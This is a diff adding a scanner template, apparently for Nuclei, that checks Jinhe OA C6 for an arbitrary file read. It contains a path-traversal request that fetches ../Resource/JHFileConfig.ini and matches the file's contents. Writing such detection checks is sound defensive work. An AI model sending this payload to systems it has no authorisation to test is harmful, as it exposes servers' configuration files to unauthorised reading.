@@ -1,0 +1,24 @@
+id: jinhe-oa-c6-upload-lfi
+info:
+  name: Jinhe OA_C6_UploadFileDownLoadnew - Arbitrary File Read
+  severity: high
+  tags:
+  - jinhe-oa-c6
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/c6/JHSoft.Web.CustomQuery/UploadFileDownLoadnew.aspx/?FilePath=../Resource/JHFileConfig.ini'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - MaxFolderTotal=1
+    - '[JHFile]'
+    - FolderTotal=1
+  - type: status
+    status:
+    - 200
